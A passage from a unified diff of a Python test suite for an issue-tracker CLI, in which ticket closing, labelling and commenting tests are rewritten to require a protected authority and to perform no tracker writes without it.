-    def test_unreadable_issue_refuses_when_a_must_rule_is_in_the_file(self) -> None:
+    def test_unreadable_issue_reports_an_error_before_protected_use(self) -> None:
         repo = self._repo()
-        self._write_passing(repo)
-        self._write_rules(repo, "- R1 [must] Use the shared logger")
         fake = CloseFake(views={})
-        with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close(fake, repo)
-        self.assertEqual(len(ctx.exception.problems), 1, ctx.exception.problems)
-        self.assertTrue(
-            ctx.exception.problems[0].startswith("cannot read ticket #7: "),
-            ctx.exception.problems,
-        )
+        with mock.patch.object(bong_tracker, "run_cmd", new=fake):
+            issue, error = bong_tracker._issue_or_error(tracker_config("github"), repo, "7")
+        self.assertIsNone(issue)
+        self.assertTrue(error)
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_unreadable_issue_refuses_even_with_no_evidence(self) -> None:
-        repo = self._repo(branch=False)
+    def test_unreadable_issue_and_no_evidence_cannot_bypass_authority(self) -> None:
         fake = CloseFake(views={})
-        with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close(fake, repo, no_evidence="prototype approved")
-        self.assertTrue(ctx.exception.problems[0].startswith("cannot read ticket #7: "), ctx.exception.problems)
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            self._close(fake, self._repo(branch=False), no_evidence="prototype approved")
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_no_must_rule_closes_reading_the_issue_once_for_the_parent_marker(self) -> None:
-        cases = (
-            ("no rules file", None),
-            ("only should rules", ["- R2 [should] Prefer small functions"]),
-        )
-        for name, rules in cases:
-            with self.subTest(case=name):
+    def test_legacy_evidence_reader_accepts_no_must_rules(self) -> None:
+        for rules in (None, ["- R2 [should] Prefer small functions"]):
+            with self.subTest(rules=rules):
                 repo = self._repo()
-                self._write_passing(repo)
+                head = self._write_passing(repo)
                 if rules is not None:
                     self._write_rules(repo, *rules)
                 fake = CloseFake()
-                with mock.patch.object(bong_tracker, "ticket_view", wraps=bong_tracker.ticket_view) as spy:
-                    result = self._close(fake, repo)
-                self.assertEqual(result["evidence"], "checked")
-                spy.assert_called_once()
-                self.assertEqual(_writes(fake.calls), [CLOSE_CMD, CLEAR_CMD])
+                self.assertEqual(self._inspect_evidence(fake, repo), head)
+                self.assertEqual(_writes(fake.calls), [])
 
-    def test_no_evidence_closes_with_a_must_rule_reading_the_issue_once_for_the_parent_marker(self) -> None:
+    def test_no_evidence_and_must_rule_cannot_bypass_protected_acceptance(self) -> None:
         repo = self._repo(branch=False)
         self._write_rules(repo, "- R1 [must] Use the shared logger")
         fake = CloseFake()
         approve_close(repo, fake)
-        with mock.patch.object(bong_tracker, "ticket_view", wraps=bong_tracker.ticket_view) as spy:
-            result = self._close(fake, repo, no_evidence="prototype approved")
-        self.assertEqual(result["evidence"], "skipped")
-        spy.assert_called_once()
-        self.assertIn(CLOSE_CMD, _writes(fake.calls))
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            self._close(fake, repo, no_evidence="prototype approved")
+        self.assertEqual(_writes(fake.calls), [])
 
     def test_unlanded_ticket_with_valid_evidence_is_refused(self) -> None:
         repo = self._repo(landed=False)
         self._write_passing(repo)
         fake = CloseFake()
-        fake.views[7] = {"number": 7, "title": "Ticket 7", "state": "OPEN", "labels": [], "body": "Touches: src/a.py\n"}
+        fake.views[7] = {"number": 7, "title": "Ticket 7", "state": "OPEN", "labels": [], "body": "Touches: literal:src/a.py\n"}
         with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close(fake, repo, parent=None)
+            self._inspect_evidence(fake, repo, parent=None)
         self.assertEqual(ctx.exception.problems, ["ticket branch is not merged into its spec branch; run land-ticket"])
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_no_evidence_closes_an_unlanded_ticket(self) -> None:
+    def test_no_evidence_cannot_close_an_unlanded_ticket(self) -> None:
         repo = self._repo(landed=False)
         fake = CloseFake()
         approve_close(repo, fake)
-        result = self._close(fake, repo, no_evidence="prototype approved")
-        self.assertEqual(result["evidence"], "skipped")
-        self.assertIn(CLOSE_CMD, _writes(fake.calls))
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            self._close(fake, repo, no_evidence="prototype approved")
+        self.assertEqual(_writes(fake.calls), [])
 
-    def test_rule_added_after_the_gate_does_not_block_a_landed_ticket(self) -> None:
-        cases = (
-            ("without a check", "- R7 [must] Added later"),
-            ("with a check", "- R7 [must] Added later | check: make lint"),
-        )
-        for name, rule_line in cases:
-            with self.subTest(case=name):
+    def test_rule_added_after_the_gate_is_not_retroactive_for_legacy_evidence(self) -> None:
+        for rule_line in ("- R7 [must] Added later", "- R7 [must] Added later | check: make lint"):
+            with self.subTest(rule=rule_line):
                 repo = self._repo()
                 head = _rev(repo, "bong/ticket-7")
                 self._write_evidence(repo, checks_text(head, rules=[]), review_text(head))
                 self._write_rules(repo, rule_line)
                 fake = CloseFake()
-                fake.views[7] = make_issue(7, READY, "src/a.py")
-                result = self._close(fake, repo)
-                self.assertEqual(result["evidence"], "checked")
-                self.assertEqual(_writes(fake.calls), [CLOSE_CMD, CLEAR_CMD])
+                self.assertEqual(self._inspect_evidence(fake, repo), head)
+                self.assertEqual(_writes(fake.calls), [])
 
     def test_rule_in_force_at_the_gate_with_a_fail_still_refuses_the_close(self) -> None:
         repo = self._repo()
@@ -2725,17 +2595,16 @@ class TestTicketCloseEvidence(unittest.TestCase):
         fake = CloseFake()
         fake.views[7] = make_issue(7, READY, "src/a.py")
         with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close(fake, repo)
+            self._inspect_evidence(fake, repo)
         self.assertEqual(
             ctx.exception.problems, ["review file .bong/handoffs/ticket-7-review.md marks rule R3 as fail"]
         )
         self.assertEqual(_writes(fake.calls), [])
 
 
-    def _close_by_issue(self, fake: CloseFake, repo: Path) -> dict:
-        """ticket_close with no parent given: the ticket's issue has to name it."""
-        with mock.patch.object(bong_tracker, "run_cmd", new=fake):
-            return bong_tracker.ticket_close(tracker_config("github"), repo, "7", True)
+    def _close_by_issue(self, fake: CloseFake, repo: Path) -> str:
+        """Inspect legacy evidence against the parent named by the issue."""
+        return self._inspect_evidence(fake, repo, parent=None)
 
     def test_head_only_in_the_spec_branch_the_issue_names_is_required(self) -> None:
         repo = self._repo(landed=False)
@@ -2764,8 +2633,8 @@ class TestTicketCloseEvidence(unittest.TestCase):
         )
         self.assertEqual(_writes(fake.calls), [])
         _git(repo, "branch", "bong/spec-2", "bong/ticket-7")
-        self.assertEqual(self._close_by_issue(fake, repo)["evidence"], "checked")
-        self.assertEqual(_writes(fake.calls), [CLOSE_CMD, CLEAR_CMD])
+        self.assertEqual(self._close_by_issue(fake, repo), _rev(repo, "bong/ticket-7"))
+        self.assertEqual(_writes(fake.calls), [])
 
     def test_issue_naming_no_parent_keeps_the_any_spec_branch_test(self) -> None:
         repo = self._repo(landed=False)
@@ -2777,10 +2646,10 @@ class TestTicketCloseEvidence(unittest.TestCase):
             "title": "Ticket 7",
             "state": "OPEN",
             "labels": [{"name": name} for name in READY],
-            "body": "Touches: src/a.py\n",
+            "body": "Touches: literal:src/a.py\n",
         }
-        self.assertEqual(self._close_by_issue(fake, repo)["evidence"], "checked")
-        self.assertEqual(_writes(fake.calls), [CLOSE_CMD, CLEAR_CMD])
+        self.assertEqual(self._close_by_issue(fake, repo), _rev(repo, "bong/ticket-7"))
+        self.assertEqual(_writes(fake.calls), [])
 
     def test_cli_parent_flag_is_a_usage_error_and_closes_nothing(self) -> None:
         repo = self._repo(landed=False)
@@ -2793,82 +2662,61 @@ class TestTicketCloseEvidence(unittest.TestCase):
         self.assertIn("unrecognized arguments: --parent 99", result.stderr)
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_cli_close_takes_the_parent_from_the_issue_and_refuses_a_head_only_in_another_spec(self) -> None:
+    def test_cli_close_without_authority_holds_before_landing_inspection(self) -> None:
         repo = self._repo(landed=False)
         self._write_passing(repo)
         _git(repo, "branch", "bong/spec-99", "bong/ticket-7")
         fake = CloseFake()
-        fake.views[7] = make_issue(7, READY, "src/a.py", parent=1)
         result = self._close_cli(repo, fake, ["7", "--verified"])
-        self.assertEqual(result.exit_code, 1, result.stderr)
-        self.assertEqual(
-            result.stdout,
-            '{"status":"refused","ticket":"7","problems":'
-            '["ticket branch bong/ticket-7 is not merged into bong/spec-1; run land-ticket"]}\n',
-        )
+        self.assertEqual(result.exit_code, 1)
+        self.assertIn("protected authority", json.loads(result.stderr)["error"])
         self.assertEqual(_writes(fake.calls), [])
 
     PARENT_REFUSAL = "issue #1 is a parent spec; a person closes it by merging the pull request"
-    PARENT_ISSUE = {"number": 1, "title": "Auth spec", "state": "OPEN", "labels": [{"name": "spec"}], "body": ""}
+    PARENT_ISSUE = {"number": 1, "title": "Auth spec", "state": "OPEN", "labels": [{"name": "spec"}], "body": "fixture spec"}
 
     def _close_number(self, fake: CloseFake, repo: Path, number: str, verified: bool = True, **kwargs) -> dict:
         with mock.patch.object(bong_tracker, "run_cmd", new=fake):
             return bong_tracker.ticket_close(tracker_config("github"), repo, number, verified, **kwargs)
 
-    def test_no_evidence_on_a_parent_spec_is_refused_and_runs_no_close_command(self) -> None:
+    def test_no_evidence_cannot_close_a_parent_without_authority(self) -> None:
         repo = self._repo()
-        fake = CloseFake()
-        fake.views[1] = dict(self.PARENT_ISSUE)
-        with self.assertRaises(bong_tracker.EvidenceError) as ctx:
+        fake = CloseFake(views={1: dict(self.PARENT_ISSUE)})
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
             self._close_number(fake, repo, "1", no_evidence="prototype approved")
-        self.assertEqual(ctx.exception.problems, [self.PARENT_REFUSAL])
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_verified_close_of_a_parent_spec_is_refused_before_its_evidence_is_read(self) -> None:
-        repo = self._repo()
-        fake = CloseFake()
-        fake.views[1] = dict(self.PARENT_ISSUE)
-        with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close_number(fake, repo, "1")
-        self.assertEqual(ctx.exception.problems, [self.PARENT_REFUSAL])
+    def test_verified_parent_cannot_close_without_authority(self) -> None:
+        fake = CloseFake(views={1: dict(self.PARENT_ISSUE)})
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            self._close_number(fake, self._repo(), "1")
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_close_wave_style_close_of_a_parent_spec_is_refused_with_the_reason(self) -> None:
-        repo = self._repo()
-        fake = CloseFake()
-        fake.views[1] = dict(self.PARENT_ISSUE)
-        with self.assertRaises(bong_tracker.EvidenceError) as ctx:
-            self._close_number(fake, repo, "1", parent=1)
-        self.assertEqual(ctx.exception.problems, [self.PARENT_REFUSAL])
+    def test_parent_argument_does_not_authorize_a_parent_close(self) -> None:
+        fake = CloseFake(views={1: dict(self.PARENT_ISSUE)})
+        with self.assertRaisesRegex(RuntimeError, "protected authority"):
+            self._close_number(fake, self._repo(), "1", parent=1)
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_cli_refuses_a_parent_spec_on_both_paths(self) -> None:
+    def test_cli_parent_close_is_held_on_both_paths(self) -> None:
         repo = self._repo()
-        fake = CloseFake()
-        fake.views[1] = dict(self.PARENT_ISSUE)
+        fake = CloseFake(views={1: dict(self.PARENT_ISSUE)})
         for argv in (["1", "--verified"], ["1", "--verified", "--no-evidence", "prototype approved"]):
             with self.subTest(argv=argv):
                 result = self._close_cli(repo, fake, argv)
-                self.assertEqual(result.exit_code, 1, result.stderr)
-                self.assertEqual(
-                    result.stdout,
-                    '{"status":"refused","ticket":"1","problems":["' + self.PARENT_REFUSAL + '"]}\n',
-                )
+                self.assertEqual(result.exit_code, 1)
+                self.assertIn("protected authority", json.loads(result.stderr)["error"])
         self.assertEqual(_writes(fake.calls), [])
 
-    def test_a_child_ticket_still_closes_on_both_paths(self) -> None:
+    def test_child_legacy_evidence_and_bypass_neither_authorize_close(self) -> None:
         repo = self._repo()
         self._write_passing(repo)
         fake = CloseFake()
-        fake.views[7] = make_issue(7, READY, "src/a.py", parent=1)
-        self.assertEqual(self._close(fake, repo)["evidence"], "checked")
-        self.assertEqual(_writes(fake.calls), [CLOSE_CMD, CLEAR_CMD])
-        repo = self._repo()
-        fake = CloseFake()
-        fake.views[7] = make_issue(7, READY, "src/a.py", parent=1)
         approve_close(repo, fake)
-        self.assertEqual(self._close(fake, repo, no_evidence="prototype approved")["evidence"], "skipped")
-        self.assertIn(CLOSE_CMD, _writes(fake.calls))
+        for options in ({}, {"no_evidence": "prototype approved"}):
+            with self.subTest(options=options), self.assertRaisesRegex(RuntimeError, "protected authority"):
+                self._close(fake, repo, **options)
+        self.assertEqual(_writes(fake.calls), [])
 
 
 class TestIssueParent(unittest.TestCase):
@@ -2876,8 +2724,10 @@ class TestIssueParent(unittest.TestCase):
         self.assertEqual(bong_tracker._extract_parent_from_issue({"body": "```\nParent: #1\n```\nParent: #2\n"}), 2)
         self.assertIsNone(bong_tracker._extract_parent_from_issue({"body": "```\nParent: #1\n```\n"}))
 
-    def test_parent_field_of_the_issue_is_read_before_the_body(self) -> None:
-        self.assertEqual(bong_tracker._extract_parent_from_issue({"parent": {"number": 3}, "body": "Parent: #1"}), 3)
+    def test_native_and_declared_parent_must_agree(self) -> None:
+        self.assertEqual(bong_tracker._extract_parent_from_issue({"parent": {"number": 3}, "body": "Parent: #3"}), 3)
+        with self.assertRaisesRegex(ValueError, "disagree"):
+            bong_tracker._extract_parent_from_issue({"parent": {"number": 3}, "body": "Parent: #1"})
 
 
 PLATFORMS = ("github", "gitea", "gitlab")
@@ -2906,7 +2756,7 @@ VIEW_5 = {
         "title": "Auth",
         "state": "OPEN",
         "labels": [{"name": "ticket"}],
-        "body": "Parent: #1\nBlocked by: #3\nTouches: src/a/**",
+        "body": "Parent: #1\nBlocked by: #3\nTouches: glob:src/a/**",
         "comments": [],
         "url": "https://git.example.test/5",
     }
@@ -3133,35 +2983,23 @@ class TestTrackerCliPerPlatform(CliTestCase):
                     [["git", "remote", "get-url", "origin"], [PLATFORM_CLIS[platform], "auth", "status"]],
                 )
 
-    def test_ensure_labels_creates_the_standard_set_per_platform(self) -> None:
+    def test_ensure_labels_requires_protected_host_per_platform(self) -> None:
         for platform in PLATFORMS:
             with self.subTest(platform=platform):
                 fake = CliFake()
                 result = self.cli(self.repo_for(platform), fake, ["ensure-labels"])
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                creates = _tracker_calls(fake, ["label", "create"])
-                self.assertEqual(len(creates), 16)
-                self.assertEqual(creates[0], ENSURE_FIRST[platform])
-                self.assertIn("awaiting-merge", creates[-5])
-                self.assertEqual([c[c.index("create") + 1] if "-n" not in c else c[c.index("-n") + 1]
-                                  for c in creates[-4:]],
-                                 ["review-security", "review-data", "review-api", "review-money"])
-                self.assertEqual(
-                    json.loads(result.stdout),
-                    {"ensured_labels": [name for name, _, _ in bong_tracker.STANDARD_LABELS]},
-                )
+                self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+                self.assertEqual(_tracker_calls(fake, ["label", "create"]), [])
+                first = bong_tracker.STANDARD_LABELS[0]
+                self.assertEqual(bong_tracker.build_label_create_cmd(platform, PLATFORM_CLIS[platform], "Bongbetic/demo", *first), ENSURE_FIRST[platform])
 
-    def test_ensure_labels_tolerates_existing_labels_and_stops_on_other_errors(self) -> None:
+    def test_provider_label_errors_cannot_trigger_unprotected_creation(self) -> None:
         repo = self.repo_for("github")
-        fake = CliFake(label_error='label "spec" already exists')
-        result = self.cli(repo, fake, ["ensure-labels"])
-        self.assertEqual(result.exit_code, 0, result.stderr)
-        self.assertEqual(len(_tracker_calls(fake, ["label", "create"])), 16)
-
-        fake = CliFake(label_error="HTTP 500: server error")
-        result = self.cli(repo, fake, ["ensure-labels"])
-        self.assertJsonError(result, "Failed creating label 'spec': HTTP 500: server error")
-        self.assertEqual(len(_tracker_calls(fake, ["label", "create"])), 1)
+        for error in ('label "spec" already exists', "HTTP 500: server error"):
+            fake = CliFake(label_error=error)
+            result = self.cli(repo, fake, ["ensure-labels"])
+            self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+            self.assertEqual(_tracker_calls(fake, ["label", "create"]), [])
 
     def test_list_command_per_platform_for_open_and_all_issues(self) -> None:
         cases = (
@@ -3173,7 +3011,11 @@ class TestTrackerCliPerPlatform(CliTestCase):
                 with self.subTest(command=argv[0], platform=platform):
                     fake = CliFake(issues=[TRIAGE_ISSUE])
                     result = self.cli(self.repo_for(platform), fake, argv)
-                    self.assertEqual(result.exit_code, 0, result.stderr)
+                    if platform == "gitlab" and argv[0] == "ready-wave":
+                        self.assertEqual(result.exit_code, 1)
+                        self.assertIn("repeated page", json.loads(result.stderr)["error"])
+                    else:
+                        self.assertEqual(result.exit_code, 0, result.stderr)
                     self.assertEqual(_tracker_calls(fake, ["issue", "list"])[0], expected[platform])
 
     def test_list_triage_names_open_issues_without_a_workflow_label(self) -> None:
@@ -3210,7 +3052,7 @@ class TestTrackerCliPerPlatform(CliTestCase):
                 self.assertEqual(result.exit_code, 0, result.stderr)
                 self.assertEqual(
                     json.loads(result.stdout),
-                    {"number": 5, "title": "Auth", "labels": ["ticket"], "touches": ["src/a/**"], "blockers": [3], "state": "OPEN"},
+                    {"number": 5, "title": "Auth", "labels": ["ticket"], "touches": ["glob:src/a/**"], "blockers": [3], "state": "OPEN"},
                 )
                 self.assertEqual(_tracker_calls(fake, ["issue", "view"]), [VIEW_COMMAND[platform]])
 
@@ -3291,57 +3133,37 @@ class TestTrackerCliPerPlatform(CliTestCase):
                 self.assertIn("--json", calls[0])
                 self.assertIn("comments", _flag(calls[0], "--json").split(","))
 
-    def test_ticket_label_edit_command_per_platform(self) -> None:
+    def test_ticket_label_requires_protected_host_per_platform(self) -> None:
         for platform in PLATFORMS:
             with self.subTest(platform=platform):
                 fake = CliFake()
-                result = self.cli(
-                    self.repo_for(platform),
-                    fake,
-                    ["ticket-label", "5", "--add", "prototype", "--remove", "in-progress"],
-                )
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(
-                    json.loads(result.stdout),
-                    {"ticket": 5, "added": ["prototype"], "removed": ["in-progress"]},
-                )
-                self.assertEqual([cmd for cmd in fake.calls if cmd[0] != "git"], [LABEL_COMMAND[platform]])
+                result = self.cli(self.repo_for(platform), fake, ["ticket-label", "5", "--add", "prototype", "--remove", "in-progress"])
+                self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+                self.assertEqual(_writes(fake.calls), [])
+                self.assertEqual(bong_tracker.build_label_edit_cmd(platform, PLATFORM_CLIS[platform], "Bongbetic/demo", "5", ["prototype"], ["in-progress"]), LABEL_COMMAND[platform])
 
-    def test_ticket_comment_per_platform_with_body_and_with_body_file(self) -> None:
+    def test_ticket_comment_requires_protected_host_for_inline_and_file_text(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
-            body_file = Path(tmp) / "comment.md"
-            body_file.write_text("Looks good", encoding="utf-8")
+            body = Path(tmp) / "comment.md"
+            body.write_text("Looks good", encoding="utf-8")
             for platform in PLATFORMS:
-                for flag in (["--body", "Looks good"], ["--body-file", str(body_file)]):
-                    with self.subTest(platform=platform, flag=flag[0]):
+                for flag in (["--body", "Looks good"], ["--body-file", str(body)]):
+                    with self.subTest(platform=platform, source=flag[0]):
                         fake = CliFake()
                         result = self.cli(self.repo_for(platform), fake, ["ticket-comment", "5", *flag])
-                        self.assertEqual(result.exit_code, 0, result.stderr)
-                        self.assertEqual(json.loads(result.stdout), {"ticket": 5, "commented": True})
-                        self.assertEqual(_writes(fake.calls), [COMMENT_COMMAND[platform]])
-                        self.assertEqual(fake.comments, ["Looks good"])
+                        self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+                        self.assertEqual(_writes(fake.calls), [])
+                        self.assertEqual(fake.comments, [])
 
-    def test_ticket_close_without_evidence_per_platform(self) -> None:
+    def test_legacy_no_evidence_approval_cannot_close_per_platform(self) -> None:
         for platform in PLATFORMS:
             with self.subTest(platform=platform):
-                fake = CliFake(views={7: make_issue(7, READY, "src/a.py", parent=1)})
+                fake = CliFake(views={7: make_issue(7, READY, "src/a.py")})
                 repo = self.repo_for(platform)
                 approve_close(repo, fake)
                 result = self.cli(repo, fake, ["ticket-close", "7", "--verified", "--no-evidence", "prototype approved"])
-                self.assertEqual(result.exit_code, 0, result.stderr)
-                self.assertEqual(
-                    json.loads(result.stdout),
-                    {
-                        "ticket": 7,
-                        "closed": True,
-                        "verified": True,
-                        "evidence": "skipped",
-                        "labels": "cleared",
-                        "comment": "posted",
-                    },
-                )
-                self.assertEqual(_writes(fake.calls), list(CLOSE_COMMANDS[platform]))
-                self.assertEqual(fake.comments, ["Closed without evidence files: prototype approved"])
+                self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+                self.assertEqual(_writes(fake.calls), [])
 
     def _repo_with_passing_evidence(self) -> tuple[Path, str]:
         """GitHub repository with bong/ticket-7 one commit ahead of main, and passing checks and review for its head."""
@@ -3358,71 +3180,38 @@ class TestTrackerCliPerPlatform(CliTestCase):
         (repo / REVIEW_FILE).write_text(review_text(head), encoding="utf-8")
         return repo, head
 
-    def test_ticket_close_with_passing_evidence_through_the_cli(self) -> None:
-        repo, head = self._repo_with_passing_evidence()
-        fake = CliFake()
-        fake.views[7] = make_issue(7, READY, "src/a.py", parent=42)
-        result = self.cli(repo, fake, ["ticket-close", "7", "--verified", "--comment", "Done"])
-        self.assertEqual(result.exit_code, 0, result.stderr)
-        self.assertEqual(
-            json.loads(result.stdout),
-            {
-                "ticket": 7,
-                "closed": True,
-                "verified": True,
-                "evidence": "checked",
-                "head_sha": head,
-                "labels": "cleared",
-                "comment": "posted",
-            },
-        )
-        self.assertEqual(
-            _writes(fake.calls),
-            [CLOSE_CMD, CLEAR_CMD, ["gh", "issue", "comment", "7", "--body-file", "-", "-R", "Bongbetic/demo"]],
-        )
-        self.assertEqual(fake.comments, ["Done"])
+    def test_passing_legacy_files_do_not_authorize_cli_close(self) -> None:
+        repo, _ = self._repo_with_passing_evidence()
+        fake = CliFake(views={7: make_issue(7, READY, "src/a.py", parent=42)})
+        result = self.cli(repo, fake, ["ticket-close", "7", "--verified"])
+        self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+        self.assertEqual(_writes(fake.calls), [])
 
-    def test_ticket_close_comment_file_becomes_the_closing_comment(self) -> None:
+    def test_close_comment_file_does_not_bypass_protected_close(self) -> None:
         repo, _ = self._repo_with_passing_evidence()
         with tempfile.TemporaryDirectory() as tmp:
             comment = Path(tmp) / "close.md"
             comment.write_text("Closed by CI\n", encoding="utf-8")
             fake = CliFake()
-            fake.views[7] = make_issue(7, READY, "src/a.py", parent=42)
             result = self.cli(repo, fake, ["ticket-close", "7", "--verified", "--comment-file", str(comment)])
-        self.assertEqual(result.exit_code, 0, result.stderr)
-        self.assertEqual(json.loads(result.stdout)["comment"], "posted")
-        self.assertEqual(fake.comments, ["Closed by CI\n"])
+        self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
+        self.assertEqual(_writes(fake.calls), [])
+        self.assertEqual(fake.comments, [])
 
-    def test_publish_plan_creates_each_child_with_its_parent_and_blocker_per_platform(self) -> None:
+    def test_publish_preview_preserves_parent_and_blocker_per_platform(self) -> None:
         for platform in PLATFORMS:
-            with self.subTest(platform=platform):
-                repo = self.repo_for(platform)
-                with tempfile.TemporaryDirectory() as tmp:
-                    plan = Path(tmp) / "plan.md"
-                    plan.write_text(LINKED_PLAN, encoding="utf-8")
-                    fake = CliFake(issues=[{"number": 1, "title": "Linked Plan", "body": "Legacy spec"}])
-                    result = self.cli(repo, fake, ["publish-plan", str(plan)])
+            with self.subTest(platform=platform), tempfile.TemporaryDirectory() as tmp:
+                plan = Path(tmp) / "plan.md"
+                plan.write_text(LINKED_PLAN, encoding="utf-8")
+                fake = CliFake()
+                result = self.cli(self.repo_for(platform), fake, ["publish-plan", str(plan), "--dry-run"])
                 self.assertEqual(result.exit_code, 0, result.stderr)
-                creates = _tracker_calls(fake, ["issue", "create"])
-                self.assertEqual([_without_description(cmd) for cmd in creates], list(CREATE_COMMANDS[platform]))
-                if platform == "gitlab":
-                    self.assertTrue(_flag(creates[0], "--description").startswith("Parent: #1\n"))
-                    self.assertEqual(_tracker_calls(fake, ["api"]), [GITLAB_LINK_COMMAND])
-                else:
-                    self.assertEqual(_tracker_calls(fake, ["api"]), [])
-                self.assertEqual(
-                    json.loads(result.stdout),
-                    {
-                        "parent_issue": 1,
-                        "parent_created": False,
-                        "tickets": [
-                            {"id": "T1", "issue_number": 101, "blocked_by": [], "blocker_links": "none", "status": "created"},
-                            {"id": "T2", "issue_number": 102, "blocked_by": [101], "blocker_links": "linked", "status": "created"},
-                        ],
-                        "warnings": [],
-                    },
-                )
+                out = json.loads(result.stdout)
+                self.assertEqual(out["parent_issue"], 1)
+                self.assertEqual([row["status"] for row in out["tickets"]], ["dry-run", "dry-run"])
+                self.assertEqual(out["tickets"][1]["blocked_by"], ["<T1>"])
+                self.assertEqual(_tracker_calls(fake, ["issue", "create"]), [])
+                self.assertEqual(_tracker_calls(fake, ["api"]), [])
 
     def test_publish_plan_dry_run_prints_the_commands_and_runs_none(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
@@ -3436,9 +3225,10 @@ class TestTrackerCliPerPlatform(CliTestCase):
         out = json.loads(result.stdout)
         self.assertEqual(out["parent_issue"], 1)
         self.assertEqual(out["tickets"][0], {"id": "T1", "cmd": CREATE_COMMANDS["github"][0], "blocked_by": [], "status": "dry-run"})
-        # T2's blocker number is a simulated stand-in for T1, not a real issue; its value is not asserted here.
+        # T1 is unresolved in a preview and remains a placeholder, never a fabricated issue number.
         self.assertEqual(out["tickets"][1]["id"], "T2")
         self.assertEqual(out["tickets"][1]["cmd"][:-2], CREATE_COMMANDS["github"][1][:-2])
+        self.assertEqual(out["tickets"][1]["blocked_by"], ["<T1>"])
         self.assertEqual(out["tickets"][1]["status"], "dry-run")
 
     def test_fenced_example_ticket_is_not_published_in_a_dry_run(self) -> None:
@@ -3513,7 +3303,7 @@ class TestTrackerCliErrors(CliTestCase):
         with tempfile.TemporaryDirectory() as tmp:
             missing = Path(tmp) / "plan.md"
             fake = CliFake()
-            result = self.cli(self.repo_for("github"), fake, ["publish-plan", str(missing)])
+            result = self.cli(self.repo_for("github"), fake, ["publish-plan", str(missing), "--dry-run"])
         self.assertJsonError(result, f"[Errno 2] No such file or directory: '{missing}'")
         self.assertEqual(fake.calls, [])
 
@@ -3522,7 +3312,7 @@ class TestTrackerCliErrors(CliTestCase):
         result = self.cli(self.repo_for("github"), fake, ["ticket-close", "7", "--no-evidence", "prototype approved"])
         self.assertJsonError(
             result,
-            "Refusing to close ticket without --verified flag after passing checks and bong-review.",
+            "a protected authority and trusted tracker adapter are required",
         )
         self.assertEqual(fake.calls, [])
 
@@ -3545,8 +3335,10 @@ class TestTrackerCliErrors(CliTestCase):
     def test_ticket_label_needs_an_add_or_remove_label(self) -> None:
         fake = CliFake()
         result = self.cli(self.repo_for("github"), fake, ["ticket-label", "5"])
-        self.assertJsonError(result, "Provide at least one --add or --remove label.")
+        self.assertJsonError(result, "a protected authority and trusted tracker adapter are required")
         self.assertEqual([cmd for cmd in fake.calls if cmd[0] != "git"], [])
+        with self.assertRaisesRegex(ValueError, "provide nonempty label changes"):
+            bong_tracker.label_edit_request("5", [], [], ["ticket"], "rev-1")
 
     def test_comment_and_comment_file_together_are_refused_before_any_command(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
@@ -3574,14 +3366,13 @@ class TestTrackerCliErrors(CliTestCase):
 class TestTrackerCliOutput(CliTestCase):
     def test_default_output_is_one_compact_line_and_pretty_indents_it(self) -> None:
         repo = self.repo_for("github")
-        argv = ["ticket-label", "5", "--add", "prototype", "--remove", "in-progress"]
-        compact = self.cli(repo, CliFake(), argv)
-        self.assertEqual(compact.stdout, '{"ticket":5,"added":["prototype"],"removed":["in-progress"]}\n')
-        pretty = self.cli(repo, CliFake(), ["--pretty", *argv])
-        self.assertEqual(
-            pretty.stdout,
-            '{\n  "ticket": 5,\n  "added": [\n    "prototype"\n  ],\n  "removed": [\n    "in-progress"\n  ]\n}\n',
-        )
+        compact = self.cli(repo, CliFake(views=VIEW_5), ["ticket-view", "5"])
+        pretty = self.cli(repo, CliFake(views=VIEW_5), ["--pretty", "ticket-view", "5"])
+        self.assertEqual(compact.exit_code, 0, compact.stderr)
+        self.assertEqual(pretty.exit_code, 0, pretty.stderr)
+        self.assertEqual(len(compact.stdout.splitlines()), 1)
+        self.assertGreater(len(pretty.stdout.splitlines()), 1)
+        self.assertEqual(json.loads(compact.stdout), json.loads(pretty.stdout))
 
 
 class TestPlatformBuilders(unittest.TestCase):
@@ -3685,8 +3476,8 @@ class TestReadyWaveMaxWorkers(CliTestCase):
         self.assertEqual(result.exit_code, 0, result.stderr)
         out = json.loads(result.stdout)
         self.assertEqual(out["max_workers"], 1)
-        self.assertEqual([t["number"] for t in out["wave"]], [50])
-        self.assertEqual([t["number"] for t in out["deferred_capacity"]], [51])
+        self.assertEqual(out["wave"], [])
+        self.assertEqual([t["number"] for t in out["not_ready"]], [50, 51])
 
     def test_without_the_flag_the_config_max_parallel_workers_applies(self) -> None:
         issues = make_spec(
@@ -3696,9 +3487,9 @@ class TestReadyWaveMaxWorkers(CliTestCase):
         result = self.cli(self.repo_for("github"), fake, ["ready-wave", "--parent", "1"])
         self.assertEqual(result.exit_code, 0, result.stderr)
         out = json.loads(result.stdout)
-        self.assertEqual(out["max_workers"], 2)
-        self.assertEqual([t["number"] for t in out["wave"]], [50, 51])
-        self.assertEqual([t["number"] for t in out["deferred_capacity"]], [52])
